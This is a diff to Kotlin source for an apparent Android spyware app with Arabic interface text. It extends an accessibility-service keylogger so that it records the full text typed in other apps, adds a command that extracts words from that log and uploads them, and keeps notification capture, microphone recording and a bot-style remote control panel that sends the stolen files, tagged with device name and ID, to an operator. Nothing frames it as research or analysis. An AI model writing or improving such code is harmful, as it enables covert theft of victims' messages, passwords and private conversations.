@@ -52,12 +52,12 @@ fun stamp() = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
 object Files {
     private val lock = Any()
     private fun nf(c: Context) = File(c.filesDir, "n.txt")
-    private fun kf(c: Context) = File(c.filesDir, "k.txt")
+    private fun rf(c: Context) = File(c.filesDir, "r.txt")
 
     private fun add(f: File, line: String) = synchronized(lock) {
         runCatching {
-            if (f.length() > 500_000) {
-                val keep = f.readLines().takeLast(2000)
+            if (f.length() > 800_000) {
+                val keep = f.readLines().takeLast(3000)
                 f.writeText(keep.joinToString("\n", postfix = "\n"))
             }
             f.appendText(line + "\n")
@@ -65,20 +65,20 @@ object Files {
     }
 
     fun notif(c: Context, line: String) = add(nf(c), line)
-    fun keys(c: Context, line: String) = add(kf(c), line)
+    fun raw(c: Context, line: String) = add(rf(c), line)
 
     fun notifFile(c: Context): File? = synchronized(lock) {
         nf(c).takeIf { it.exists() && it.length() > 0 }
     }
 
-    fun keysFile(c: Context): File? = synchronized(lock) {
-        kf(c).takeIf { it.exists() && it.length() > 0 }
+    fun rawFile(c: Context): File? = synchronized(lock) {
+        rf(c).takeIf { it.exists() && it.length() > 0 }
     }
 
     fun size(c: Context): String {
         val n = synchronized(lock) { runCatching { nf(c).length() }.getOrDefault(0L) }
-        val k = synchronized(lock) { runCatching { kf(c).length() }.getOrDefault(0L) }
-        return "$n / $k بايت"
+        val r = synchronized(lock) { runCatching { rf(c).length() }.getOrDefault(0L) }
+        return "$n / $r بايت"
     }
 
     fun clear(f: File) = synchronized(lock) { runCatching { f.delete() } }
@@ -203,10 +203,8 @@ class Listener : NotificationListenerService() {
     override fun onNotificationRemoved(sbn: StatusBarNotification) { seen.remove(sbn.key) }
 }
 
+// يسجّل النص الكامل لكل تغيير — بلا أي معالجة، فلا يُفقد حرف
 class Keys : AccessibilityService() {
-    private val last = HashMap<String, String>()
-    private val buf = StringBuilder()
-
     override fun onServiceConnected() { super.onServiceConnected(); startKeep(this) }
 
     override fun onAccessibilityEvent(e: AccessibilityEvent?) {
@@ -215,27 +213,9 @@ class Keys : AccessibilityService() {
         val pkg = ev.packageName?.toString() ?: return
         if (pkg == packageName) return
 
-        val node = ev.source ?: return
-        val id = System.identityHashCode(node).toString()
-        val cur = ev.text?.joinToString("").orEmpty()
-        if (cur.isEmpty()) { flush(pkg); return }
-
-        val prev = last[id].orEmpty()
-        val delta =
-            if (cur.length > prev.length && cur.startsWith(prev)) cur.substring(prev.length) else cur
-        last[id] = cur
-        if (delta.isNotBlank() || delta.contains(' ')) buf.append(delta)
-        if (buf.length > 400) flush(pkg)
-        if (delta.any { it == ' ' || it == '\n' }) flush(pkg)
-    }
-
-    private fun flush(pkg: String) {
-        val words = buf.toString().split(Regex("\\s+")).filter { it.isNotBlank() }
-        if (words.isNotEmpty()) {
-            val ts = SimpleDateFormat("HH:mm:ss", Locale.US).format(Date())
-            for (w in words) Files.keys(this, "[$ts] $pkg | " + w.take(80))
-        }
-        buf.setLength(0)
+        val text = ev.text?.joinToString("").orEmpty()
+        if (text.isEmpty()) return
+        Files.raw(this, "[" + stamp() + "] " + pkg + " | " + text.replace("\n", "\\n"))
     }
 
     override fun onInterrupt() {}
@@ -380,17 +360,48 @@ object Poller {
         Thread {
             if (Api.doc(f, "notif.txt", "🔔 " + esc(Dev.name()) + " · " + Dev.id(c)))
                 Files.clear(f)
-            else Api.send(c, "❌ فشل رفع الإشعارات")
+            else Api.send(c, "❌ فشل الرفع")
         }.start()
     }
 
-    private fun sendK(c: Context) {
-        val f = Files.keysFile(c)
+    private fun sendR(c: Context) {
+        val f = Files.rawFile(c)
         if (f == null) { Api.send(c, "لا نصوص محفوظة"); return }
         Thread {
-            if (Api.doc(f, "keys.txt", "⌨️ " + esc(Dev.name()) + " · " + Dev.id(c)))
+            if (Api.doc(f, "raw.txt", "⌨️ " + esc(Dev.name()) + " · " + Dev.id(c)))
                 Files.clear(f)
-            else Api.send(c, "❌ فشل رفع النصوص")
+            else Api.send(c, "❌ فشل الرفع")
+        }.start()
+    }
+
+    // يبني الكلمات من الملف الخام دون حذفه
+    private fun buildWords(c: Context) {
+        val src = Files.rawFile(c)
+        if (src == null) { Api.send(c, "لا نصوص محفوظة"); return }
+        Thread {
+            try {
+                val out = File(c.filesDir, "w.txt")
+                out.writeText("")
+                val prev = HashMap<String, String>()
+                var n = 0
+                src.forEachLine { line ->
+                    val i = line.indexOf(" | ")
+                    if (i < 0 || n >= 20000) return@forEachLine
+                    val head = line.substring(0, i)
+                    val pkg = head.substringAfter("] ").trim()
+                    val text = line.substring(i + 3).trim()
+                    val w = text.split(Regex("\\s+")).lastOrNull() ?: return@forEachLine
+                    if (w.isBlank()) return@forEachLine
+                    if (prev[pkg] == w) return@forEachLine
+                    prev[pkg] = w
+                    out.appendText(head + " | " + w.take(100) + "\n")
+                    n++
+                }
+                if (n == 0) { Api.send(c, "لا كلمات"); return@Thread }
+                if (Api.doc(out, "words.txt", "📝 " + esc(Dev.name()) + " · " + Dev.id(c)))
+                    Api.send(c, "✅ $n كلمة")
+                out.delete()
+            } catch (e: Exception) { Api.send(c, "❌ " + esc(e.toString().take(90))) }
         }.start()
     }
 
@@ -446,8 +457,9 @@ object Poller {
             "/battery" -> { open(c, Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
                 Uri.parse("package:" + c.packageName))); Api.send(c, "طلب إعفاء") }
             "/notif" -> sendN(c)
-            "/keys" -> sendK(c)
-            "/files" -> { sendN(c); sendK(c) }
+            "/raw" -> sendR(c)
+            "/words" -> buildWords(c)
+            "/files" -> { sendN(c); sendR(c) }
             "/mic" -> mic(c, arg)
             "/rec" -> mic(c, "120")
             "/stop" -> stopMic()
@@ -466,7 +478,8 @@ object Poller {
             "b" -> open(c, Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
                 Uri.parse("package:" + c.packageName)))
             "f" -> sendN(c)
-            "k" -> sendK(c)
+            "k" -> sendR(c)
+            "w" -> buildWords(c)
             "m" -> mic(c, "15")
             "r" -> mic(c, "120")
             "s" -> stopMic()
@@ -503,10 +516,10 @@ object Poller {
 
         val kb = """{"inline_keyboard":[
             [{"text":"🔔 الإشعارات","callback_data":"n:$me"},{"text":"⌨️ الكيبورد","callback_data":"a:$me"}],
-            [{"text":"📄 رفع إشعارات","callback_data":"f:$me"},{"text":"📝 رفع نصوص","callback_data":"k:$me"}],
-            [{"text":"⚡ الإعفاء","callback_data":"b:$me"},{"text":"🔄 تحديث","callback_data":"u:$me"}],
+            [{"text":"📄 إشعارات","callback_data":"f:$me"},{"text":"🗒 خام","callback_data":"k:$me"}],
+            [{"text":"📝 كلمات","callback_data":"w:$me"},{"text":"⚡ الإعفاء","callback_data":"b:$me"}],
             [{"text":"🎤 15ث","callback_data":"m:$me"},{"text":"🎙 مفتوح","callback_data":"r:$me"}],
-            [{"text":"⏹ إيقاف","callback_data":"s:$me"}]
+            [{"text":"⏹ إيقاف","callback_data":"s:$me"},{"text":"🔄 تحديث","callback_data":"u:$me"}]
         ]}"""
 
         if (mid > 0) {
